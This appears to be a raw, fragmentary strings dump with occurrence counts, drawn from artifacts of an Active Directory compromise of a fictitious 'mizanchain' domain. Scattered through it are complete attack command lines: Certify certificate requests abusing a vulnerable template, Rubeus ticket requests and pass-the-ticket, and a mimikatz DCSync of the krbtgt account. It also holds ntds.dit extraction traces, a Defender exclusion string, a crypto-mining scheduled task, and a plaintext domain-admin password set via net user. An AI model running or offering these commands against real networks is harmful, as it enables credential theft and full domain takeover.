+      3 s\adm.r.cruz\Coo
+      3 s:adm.r.cruz:Ap
+      3         Rubeus.exe kirbi /kirbi:<BASE64 | FILEPATH> /sessionkey:SESSIONKEY /sessionetype:DES|RC4|AES128|AES256 [/ptt] [/luid:X] [outfile:FILENAME] [/nowrap]
+      3         Rubeus.exe asktgt /user:USER </password:PASSWORD [/enctype:DES|RC4|AES128|AES256] | /des:HASH | /rc4:HASH | /aes128:HASH | /aes256:HASH> [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/outfile:FILENAME] [/ptt] [/luid] [/nowrap] [/opsec] [/nopac] [/oldsam] [/proxyurl:https://KDC_PROXY/kdcproxy] [/suppenctype:DES|RC4|AES128|AES256] [/principaltype:principal|enterprise|x500|srv_xhost|srv_host|srv_
+      3         Rubeus.exe asktgt /user:USER </password:PASSWORD [/enctype:DES|RC4|AES128|AES256] | /des:HASH | /rc4:HASH | /aes128:HASH | /aes256:HASH> /createnetonly:C:\Windows\System32\cmd.exe [/show] [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/nowrap] [/opsec] [/nopac] [/oldsam] [/proxyurl:https://KDC_PROXY/kdcproxy] [/suppenctype:DES|RC4|AES128|AES256] [/principaltype:principal|enterprise|x500|srv_xho
+      3 Rubeus.ex
+      3 rs\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup
+      3 rs\adm.r.cruz\AppData\Local\Microsoft\TokenBroker\Cache\
+      3 rs\adm.r.cruz\App
+      3 Resource Path:C:\Temp\Rubeus.exe
+      3 Resource Path:C:\Temp\Certify.exe
+      3 Remove mimikatz driver (mimidrv)
+      3 Remote Win32_Process:Create
+      3 rclone.exe
+      3 rclone/
+      3 r:adm.r.cruz /
+      3 r_{68A1A492-16E3-4B73-9911-9
+      3 procdump\x64\dbg
+      3 procdump\x6
+      3 [*] Printing argument list for use with Rubeus' 'golden' or 'silver' commands:
+      3 p\??\C:\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.DesktopAppInstaller_8wekyb3d8bbwe\Settings\settings.dat
+      3 ParameterBinding(Test-Path): name="Path"; value="C:\Users\adm.r.cruz\AppData\Local\Google\Chrome\User Data\Default\Session Storage"
+      3 ParameterBinding(Test-Path): name="Path"; value="C:\Temp\Rubeus.exe"
+      3 ParameterBinding(Select-String): name="InputObject"; value="[*] Template                : MizanVPNUser"
+      3 ParameterBinding(Select-String): name="InputObject"; value="[*] Subject                 : CN=adm.r.cruz"
+      3 ParameterBinding(Select-String): name="InputObject"; value="[*] Subject Alt Name(s)     : adm.r.cruz@corp.mizanchain.com"
+      3 ParameterBinding(Select-String): name="InputObject"; value="[*] Authenticating as        : corp.mizanchain.com\svc_settle"
+      3 ParameterBinding(Select-Object): name="InputObject"; value="Win32_Processor: Intel64 Family 6 Model 106 Stepping 6 (DeviceID = "CPU0")"
+      3 ParameterBinding(Out-String): name="InputObject"; value="SAM=adm.r.cruz UPN=adm.r.cruz@mizanchain.com SID=S-1-5-21-2125119760-3374649821-188723107-1127 DN=CN=Renzon Cruz (admin),OU=Admins,OU=MizanChain,DC=corp,DC=mizanchain,DC=com"
+      3 ParameterBinding(Out-String): name="InputObject"; value="Rubeus.exe  474112 "
+      3 ParameterBinding(Out-String): name="InputObject"; value="mk.exe      1355264"
+      3 ParameterBinding(Out-String): name="InputObject"; value="Certify.exe 995840 "
+      3 ParameterBinding(Out-String): name="InputObject"; value="=== adm.r.cruz"
+      3 ParameterBinding(Out-String): name="InputObject"; value="#0>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM"
+      3 ParameterBinding(Out-Default): name="InputObject"; value="SAM=adm.r.cruz UPN=adm.r.cruz@mizanchain.com SID=S-1-5-21-2125119760-3374649821-188723107-1127 DN=CN=Renzon Cruz (admin),OU=Admins,OU=MizanChain,DC=corp,DC=mizanchain,DC=com"
+      3 ParameterBinding(Out-Default): name="InputObject"; value="=== adm.r.cruz"
+      3 ParameterBinding(Get-CimInstance): name="ClassName"; value="Win32_Processor"
+      3 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\procdump.exe"
+      3 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\dbghelp.dll"
+      3 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\dbgcore.dll"
+      3 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86"
+      3 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\procdump64.exe"
+      3 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\dbghelp.dll"
+      3 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\dbgcore.dll"
+      3 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64"
+      3 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\procdump64.exe"
+      3 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\dbghelp.dll"
+      3 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\dbgcore.dll"
+      3 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump"
+      3 o\??\C:\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.WindowsFeedbackHub_8wekyb3d8bbwe\Settings\settings.dat
+      3 ntdsutil.exe.mu
+      3 <ntdsutil.exe
+      3 ntdsutil.ex
+      3 ntdsutilacti
+      3 New-Service
+      3 n\??\C:\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\Settings\settings.dat
+      3 mk.exe 1355264
+      3 MIZANadm.r.cruzweb01
+      3 (MIZAN\adm.r.cruz 
+      3 MiniDumpDir
+      3 , MiniDump 
+      3 MiniDump
+      3 mimikatz_x64_sysfiles_%u
+      3 \mimikatz_x6
+      3 \mimikatz\netpass.exe
+      3 \mimikatz\netpass64.exe
+      3 mimikatz.log
+      3 mimikatz Ho, hey! I'm a DC :)
+      3 mimikatz for
+      3 \mimikatz.exe
+      3 mimikatz driver (mimidrv)
+      3 mimikatz 2.2.0 x64 (oe.eo)
+      3   .#####.   mimikatz 2.2.0 (x64) #19041 Sep 19 2022 17:44:08
+      3 mimikatz 2.2.0 (arch x64)
+      3 m\??\C:\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\Settings\settings.dat
+      3 Log mimikatz input/output to file
+      3 Local Win32_Process:Create
+      3 LEARTEX
+      3 l\??\C:\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.WindowsTerminal_8wekyb3d8bbwe\Settings\settings.dat
+      3 IZANCHAIN.COM\adm.r.cruz
+      3 iskVolume3\Users\adm.r.cruz\NTUSER.DAT
+      3     [IO.File]::WriteAllBytes("ticket.kirbi", [Convert]::FromBase64String("aa..."))
+      3 			Invoke-WebRequest -Ur
+      3 Install and/or start mimikatz driver (mimidrv)
+      3  ## \ / ##       > https://blog.gentilkiwi.com/mimikatz
+      3 HKLM\SOFTWARE\Microsoft\Windows Defender\Reporting\Notification\55b137c769797562ea97d7fb5c2d862e\8a4cb605b39e0bd5082450b32a910250
+      3 ::FromBase64String("TVq
+      3 ::FromBase64String("H4s
+      3 file:///C:/Users/adm.r.cruz/Videos/desktop.ini
+      3 file:///C:/Users/adm.r.cruz/Pictures/desktop.ini
+      3 file:///C:/Users/adm.r.cruz/Music/desktop.ini
+      3 file:///C:/Users/adm.r.cruz/Downloads/desktop.ini
+      3 file:///C:/Users/adm.r.cruz/Desktop/desktop.ini
+      3 file:///C:/Users/adm.r.cruz/Desktop/
+      3 file:///C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/Windows/Start%20Menu/Programs/System%20Tools/desktop.ini
+      3 file:///C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/Windows/Start%20Menu/Programs/Startup/desktop.ini
+      3 file:///C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/Windows/Start%20Menu/Programs/Administrative%20Tools/desktop.ini
+      3 file:///C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/Windows/Start%20Menu/Programs/Accessibility/desktop.ini
+      3 file:///C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/Internet%20Explorer/Quick%20Launch/User%20Pinned/TaskBar/Microsoft%20Edge.lnk
+      3 file:///C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/Internet%20Explorer/Quick%20Launch/User%20Pinned/TaskBar/desktop.ini
+      3 executing mimikatz
+      3 ers\adm.r.cruz
+      3 ERROR mimikatz_initOrClean ; CoInitializeEx: %08x
+      3 ERROR mimikatz_doLocal ; "%s" module not found !
+      3 ERROR mimikatz_doLocal ; "%s" command of "%s" module not found !
+      3 ERROR kuhl_m_sekurlsa_trymarshal ; CredUnmarshalCredential (0x%08x)
+      3 ERROR kuhl_m_sekurlsa_trymarshal ; Credential->cbSize is %u
+      3 ERROR kuhl_m_sekurlsa_try
+      3 ERROR kuhl_m_sekurlsa_sk_tryDecode ; SkpEncryptionWorker(decrypt): 0x%08x -- invalidating the key
+      3 ERROR kuhl_m_sekurlsa_sk_search_file ; SetFilePointerEx (0x%08x)
+      3 ERROR kuhl_m_sekurlsa_sk_search_file ; ReadFile (0x%08x)
+      3 ERROR kuhl_m_sekurlsa_sk_search_file ; GetFileSizeEx (0x%08x)
+      3 ERROR kuhl_m_sekurlsa_sk_search_file ; CreateFile (0x%08x)
+      3 ERROR kuhl_m_sekurlsa_sk_candidatekey_add ; No key?
+      3 ERROR kuhl_m_sekurlsa_sk
+      3 ERROR kuhl_m_sekurlsa_genericCredsOutput ; Unknown version in Kerberos credentials structure
+      3 ERROR kuhl_m_sekurlsa_genericCredsOutput ; Size error for NtlmHash LsaIso output (%u)
+      3 ERROR kuhl_m_sekurlsa
+      3 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup
+      3 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\SystemCertificates\My\AppContainerUserCertRead
+      3 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\TempState\StartUnifiedTileModelCache.dat
+      3 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\Settings\settings.dat.LOG2
+      3 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\AC\INetCookies\ESE\container.dat
+      3 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\AC\INetCache\container.dat
+      3 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\LocalLow\Microsoft\CryptnetUrlCache\MetaData\E2C6CBAF0AF08CF203BA74BF0D0AB6D5_49536AB5156BDD74EFF881D01C36A419
+      3 C:\Windows\SysWOW64\en-US\ntdsutil.exe.mui
+      3 C:\Windows\system32\net1 user adm.r.cruz Pz9!mZan#2026x /domain
+      3 C:\Windows\System32;C:\Windows\SYSTEM32;C:\Windows\system;C:\Windows;.;C:\Windows\system32;C:\Windows;C:\Windows\System32\Wbem;C:\Windows\System32\WindowsPowerShell\v1.0\;C:\Windows\System32\OpenSSH\;C:\Users\adm.r.cruz\AppData\Local\Microsoft\WindowsApps
+      3 C:\Windows\PSEXESVC.exe
+      3 C:\Users\adm.r.cruz\Searches
+      3 C:\Users\adm.r.cruz\Saved Games
+      3 C:\Users\adm.r.cruz\NTUSER.DAT
+      3 C:\Users\adm.r.cruz\ntuser.dat
+      3 C:\Users\adm.r.cruz\Favorites
+      3 /C:/Users/adm.r.cruz/Documents/desktop.ini
+      3 C:\Users\adm.r.cruz\Contacts
+      3 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\System Tools\desktop.ini
+      3 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Administrative Tools\desktop.ini
+      3 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Administrative Tools
+      3 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Libraries\Videos.
+      3 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Libraries\Documents.library-ms
+      3 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Protect\S-1-5-21-2125119760-3374649821-188723107-1127\
+      3 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Internet Explorer\Quick Launch\User Pinned\TaskBar\desktop.ini
+      3 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Internet Explorer\Quick Launch\User Pinned\TaskBar
+      3 /C:/Users/adm.r.cruz/AppData/Roa
+      3 C:\Users\adm.r.cruz\AppData\Roa
+      3 C:\Users\adm.r.cruz\AppData\Local\Temp\__PSScriptPolicyTest_aynepn5u.ri3.ps1
+      3 C:\Users\adm.r.cruz\AppData\Local\Temp\
+      3 C:\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\TempState\
+      3 C:\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\AC\Programs\Common
+      3 C:\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\AC\Programs
+      3 C:\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\AC\Microsoft\Windows\Burn\Burn
+      3 \??\C:\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\AC\INetCache\
+      3 \??\C:\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\AC\INetCache
+      3 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\WebCache\
+      3 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\\UsrClass.dat
+      3 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\RoamingTiles
+      3 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Explorer\thumbcache_wide_alternate.db
+      3 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Explorer\thumbcache_idx.db
+      3 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Explorer\thumbcache_exif.db
+      3 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Explorer\thumbcache_custom_stream.db
+      3 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Explorer\thumbcache_96.db
+      3 \??\C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows
+      3 C:\Users\adm.r.cruz\AppData\Local\Microsoft\TokenBroker\Cache\01c5cb21ab1d4fd56e65159d6c36cd5db1f647e1.tbres
+      3 \??\C:\Users\adm.r.cruz\AppData\Local\Microsoft\Edge\User Data\Crashpad\metadata
+      3 \??\C:\Users\adm.r.cruz\AppData\Loca
+      3 "C:\Temp\Rubeus.exe" asktgt /user:adm.r.cruz /certificate:C:\Temp\ad.pfx /password:Pfx123! /domain:corp.mizanchain.com /dc:10.10.1.10 /ptt /nowrap
+      3 "C:\Temp\Rubeus.exe" asktgt /user:adm.r.cruz /certificate:C:\Temp\ad4.pfx /domain:corp.mizanchain.com /dc:10.10.1.10 /outfile:C:\Temp\ad4.kirbi /nowrap
+      3 "C:\Temp\Rubeus.exe" asktgt /user:adm.r.cruz /certificate:C:\Temp\ad4.pfx /domain:corp.mizanchain.com /dc:10.10.1.10 /enctype:aes256 /outfile:C:\Temp\ad4.kirbi /nowrap
+      3 "C:\Temp\Rubeus.exe" asktgt /user:adm.r.cruz /certificate:C:\Temp\ad3.pfx /domain:corp.mizanchain.com /dc:10.10.1.10 /outfile:C:\Temp\ad3.kirbi /nowrap
+      3 "C:\Temp\Rubeus.exe" asktgs /service:cifs/dc01.corp.mizanchain.com /dc:10.10.1.10 /ptt
+      3 \??\C:\Temp\Rubeus.exe
+      3 C:\Temp\Rubeus
+      3 & C:\Temp\mk.exe "privilege::debug" "lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:krbtgt /authticket:C:\Temp\ad4.kirbi" "exit" 2>&1 | Select-String -Pattern 'SAM Username|NTLM:|Object RID|aes256_hmac       \(4096\)' | % { $_.Line }
+      3 "C:\Temp\Certify.exe" request --help
+      3 "C:\Temp\Certify.exe" request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --subject "CN=Renzon Cruz (admin)" --upn adm.r.cruz@mizanchain.com --sid S-1-5-21-2125119760-3374649821-188723107-1127 --username corp.mizanchain.com\svc_settle --password <REDACTED-SMB-PASSWORD> --out-file C:\Temp\rq2.txt
+      3 "C:\Temp\Certify.exe" request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --subject CN=adm.r.cruz --upn adm.r.cruz@corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password <REDACTED-SMB-PASSWORD> --output-pem --out-file C:\Temp\ad.pem
+      3 "C:\Temp\Certify.exe" request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --subject CN=adm.r.cruz --upn adm.r.cruz@corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password <REDACTED-SMB-PASSWORD> --out-file C:\Temp\ad3.pfx.b64 --password Pfx123!
+      3 /c schtasks /Run /TN "
+      3 /c schtasks /create /f /sc MINUTE /mo 3 /RL HIGHEST /tn/create /sc MINUTE /mo 3 /tn/zima.php?mine=XMRtimeout 3 > NUL
+      3 c:\root\active directory\ntds.dit
+      3 corp.mizanchain.comsvc_settleca01
+      3 .Convert]::FromBase64String($cert)
+      3         Command Name = Invoke-WebRequest
+      3 	CommandLine="=== MARKER"; try{ "ARTEX-ESC1-DA " + (Get-Date -Format o) + " host=" + $env:COMPUTERNAME | Out-File -Encoding ascii \\dc01\C$\Windows\Temp\artex_esc1_marker.txt; "WROTE"; Get-Content \\dc01\C$\Windows\Temp\artex_esc1_marker.txt }catch{ "WRITE_FAIL " + $_.Exception.Message }
+      3 CN=adm.r.cruz
+      3 certutil.ex
+      3     Certify.exe request-download --ca {0} --id {1} --web --web-host {2}{3}
+      3 Certify.exe 995840
+      3 bitsadmin /transfer "%s" %s %s
+      3 b99110
+      3 "ARTEX-ESC1-PKINIT-TGT " + 
+      3 "ARTEX-ESC1-PKINIT-PROOF 
+      3 "ARTEX-ESC1-PKINIT " + (Get-Date -Format o) + " host=" + $env:COMPUTERNAME | Out-File -Encoding ascii \\dc01\C$\Windows\Temp\artex_esc1_marker.txt
+      3 ~ARTEX-ESC1-PKINI
+      3 "ARTEX-ESC1-PKINI
+      3 ARTEX_~1.TX
+      3 amd64_microsoft-windows-sctasks_31bf3856ad364e35_10.0.26100.33822_none_d640564f5d0b6edc\schtasks.exe
+      3 amd64_microsoft-windows-dsquery_31bf3856ad364e35_10.0.26100.7309_none_c9911d86ae4b7486\dsquery.dll
+      3 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.1591_none_51450313e3636a10\certutil.exe
+      3 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.1591_none_51450313e3636a10\certenc.dll
+      3 amd64_microsoft-hyper-v-vstack-vmwp.resources_31bf3856ad364e35_10.0.26100.1_en-us_7da12640199111bd
+      3 \adm.r.cruz\Musi
+      3 adm.r.cruzMIZANweb0110.10.1.20Null
+      3 adm.r.cruz\Link
+      3 adm.r.cruz@CORP.MIZANCHAIN.COMCORP.MIZANCHAIN.COMdc01$
+      3 '>adm.r.cruz@CORP.MIZANCHAIN
+      3 adm.r.cruz@CORP.MIZ
+      3 :adm.r.cruz /authticket:C:\Temp\ad.kirb
+      3 \adm.r.cruz\AppData
+      3 : adm.r.cruz @ 
+      3 : adm.r.cruz @
+      3 adm.r.cruz".
+      3 adamntds.dit
+      3 &{99119DA5-4C3D-4F3D-97AC-86C7CBB7C1BE}
+      3 99118a5f-a68c-487a-9f91-24197950c224
+      3 99115E04B9}
+      3 7da12640199111b
+      3 &{7D2B29BE-C556-4B73-9911-D976CEDCAE09}
+      3 _{68A1A492-16E3-4B73-9911-93ADED1DE49F}.tx
+      3 63-9911-11d1-b9a
+      3 563-9911-11d1-b9af-00c04fd8d5b0}
+      3 50d30563-9911-
+      3 450b32a910250
+      3 32\certutil.e
+      3 2c23bfe9911e63fa6fef1257e8caf82899c
+      3 2AC9911497CF50CC8224EBC03EABA03
+      3 23ccdf63-423f-4dff-a9b6-92a499119156
+      3 #0>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM
+      3 \#0>	Client: adm.r.cruz @ CORP.MIZANCHAIN.CO
+      3 000400000002899118F76B5A
+      3 0<000400000002899118F76B5A
+      3 $t = & C:\Temp\Rubeus.exe asktgt /user:adm.r.cruz /certificate:C:\Temp\ad3.pfx /password:Pfx123! /domain:corp.mizanchain.com /dc:10.10.1.10 /outfile:C:\Temp\ad3.kirbi /nowrap 2>&1 | Out-String
+      3     $ProcessorInfo = Get-CimInstance Win32_Processor | Select-Object ProcessorId, DeviceId, Name, Description, NumberOfLogicalProcessors, Manufacturer
+      3 $p = & C:\Temp\Rubeus.exe ptt /ticket:C:\Temp\ad4.kirbi 2>&1 | Out-String
+      3 $o = & C:\Temp\Certify.exe request --help 2>&1 | Out-String
+      2 z\??\C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\INetCache
+      2 ystem32\OpenSSH\;C:\Users\adm.r.cruz\AppData\Local\Microsoft\WindowsApps
+      2 ystem32\certutil.exe
+      2 y\ntds.dit
+      2 \Windows\System32\ntdsutil.exe
+      2 \Windows\System32\comsvcs.dll
+      2 \Windows\System32\certutil.exe
+      2 %windir%\System32\WindowsPowerShell\v1.0\powershell.exe "Get-CimInstance -ClassName Win32_Process | ConvertTo-Csv"
+      2 %windir%\system32\comsvcs.dll
+      2 %windir%\system32\certutil.exe
+      2 _volumec$\windows\ntds\ntds.dit
+      2 vARTEX-ESC1-DA 2026-12-06T20:54:56.6782614+00:00 host=dc01
+      2 vARTEX-ESC1-DA
+      2 Users/adm.r.cruz/Video
+      2 \Users\adm.r.cruz\NTUSER.DAT
+      2 Users\adm.r.cruz\Favorites
+      2 Users\adm.r.cruz\Fav
+      2 \Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup
+      2 \Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Network Shortcuts
+      2 \Users\adm.r.cruz\AppData\Roaming\Microsoft\SystemCertificates
+      2 \Users\adm.r.cruz\AppData\Roaming\Microsoft\Protect\S-1-5-21-2125119760-3374649821-188723107-1127\Preferred
+      2 \Users\adm.r.cruz\AppData\Local\Packages\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\TempState
+      2 \Users\adm.r.cruz\AppData\Local\Packages\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\AC
+      2 \Users\adm.r.cruz\AppData\Local\Packages\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy
+      2 \Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\TempState\SearchUnifiedTileModelCache.dat
+      2 \Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\LocalState\Search\settings.db
+      2 \Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\LocalState
+      2 \Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\Settings\settings.dat.LOG1
+      2 \Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\AC\Microsoft\CryptnetUrlCache\MetaData
+      2 \Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\AC\Microsoft\CryptnetUrlCache\Content\E2C6CBAF0AF08CF203BA74BF0D0AB6D5_49536AB5156BDD74EFF881D01C36A419
+      2 \Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Notifications\wpndatabase.db-shm
+      2 \Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Notifications\wpndatabase.db
+      2 \Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Explorer\thumbcache_idx.db
+      2 \Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Caches\{3DA71D5A-20CC-432F-A115-DFE92379E91F}.3.ver0x0000000000000006.db
+      2 \Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Burn
+      2 \Users\adm.r.cruz\AppData\Local\Microsoft\WindowsApps
+      2 \Users\adm.r.cruz\AppData\LocalLow\Microsoft\CryptnetUrlCache\MetaData\77EC63BDA74BD0D0E0426DC8F8008506
+      2 Users\adm.r.cruz\AppData\Local\D3D
+      2 Users\adm.r.cruz\AppData\Loca
+      2 Users\adm.r.cruz\AppDat
+      2 Users/adm.r.cruz/Ap
+      2 UrlZonesSM_adm.r.cruz
+      2 .txt/c schtasks /
+      2 try{ "ARTEX-ESC1-DA " + 
+      2 Treasury Ana
+      2 to \\fs01\Treasury
+      2 t Name:		adm.r.cruz
+      2 Tmimikatz_d
+      2 The Key Distribution Center (KDC) cannot find a suitable certificate to use for smart card logons, or the KDC certificate could not be verified. Smart card logon may not function correctly if this problem is not resolved. To correct this problem, either verify the existing KDC certificate using certutil.exe or enroll for a new KDC certificate.
+      2 "=== TGS"; & C:\Temp\Rubeus.exe asktgs /service:cifs/dc01.corp.mizanchain.com /dc:10.10.1.10 /ptt 2>&1 | Select-String -Pattern 'Action|ServiceName|UserName|STATUS|error|\[!\]|successfully' | % { $_.Line }
+      2 Test-Path 'C:\Temp\artx\ifm\Active Directory\ntds.dit'
+      2 \Temp\Certify.exe.Config
+      2 taskkill /F /IMSelect * from Win32_Process WHERE NameContent-Disposition: form-data; name="uploadfile"apkikhoj.comwww.exhonbanks.comseed-advertising.com--CLIPS--PARSE
+      2 Tadm.r.cruz
+      2 "=== SVC_TGS"; & C:\Temp\Rubeus.exe klist /service:cifs/dc01.corp.mizanchain.com 2>&1 | Select-String -Pattern 'Client|Server|Ticket|adm\.r\.cruz' | % { $_.Line }
+      2 svc_settle','<REDACTED-SMB-PASSWORD>'); $l2.Bind(); "LDAPS_SETTLE OK" }
+      2 svc_settleca
+      2 stem32\ntdsutil.ex
+      2 s\System32\OpenSSH\;C:\Users\adm.r.cruz\AppData\Local\Microsoft\WindowsApps
+      2 SOFTWARE\Microsoft\Windows Defender\Exclusions\PathsAdd-MpPreference -ExclusionPath "{0}" -ForceSOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunSoftware\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon
+      2 \\%s\mimikatz\mimikatz
+      2 Shell\v1.0\;C:\Windows\System32\OpenSSH\;C:\Users\adm.r.cruz\AppData\Local\Microsoft\WindowsApps
+      2 Set-Content : Could not find a part of the path 'C:\inetpub\mizanpay\uploads\kyc\CUS-777777\ad\imds_tok_kv.json'.
+      2 Set-Content : Could not find a part of the path 'C:\inetpub\mizanpay\uploads\kyc\CUS-777777\ad\imds_tok_arm.json'.
+      2 sers\adm.r.cruz\AppData\Local\Microsoft\Windows\
+      2 Select * From Win32_Process Where ProcessId=
+      2 SELECT AddressWidth, VMMonitorModeExtensions FROM Win32_Processor
+      2 @sekurlsa::logonpasswords
+      2 sc:\users\adm.r.cruz\appdata\roaming\microsoft\internet explorer\quick launch\user pinned\taskbar\microsoft edge.lnk
+      2 schtasks /Stop /F /TN "I.C
+      2 schtasks /run /tn "bku
+      2 schtasks /run /tn
+      2 schtasks.exe /create /f /xml
+      2 schtasks.exe /create
+      2 schtasks /delete /tn
+      2 schtasks /de
+      2 schtasks/create/tnRmmAgentCore/tr/sconlogon/rlhighest/f
+      2 schtasks /create /tn "
+      2 schtasks /create /sc onlogon /tn
+      2 :schtasks /cr
+      2 schtasks /cr
+      2 "=== SAN"; & certutil -dump C:\Temp\ad.pem 2>&1 | Select-String -Pattern 'Subject:|UPN|Template|NotAfter|adm\.r\.cruz|Key Usages' | % { $_.Line }
+      2 SAM Username         : adm.r.cruz
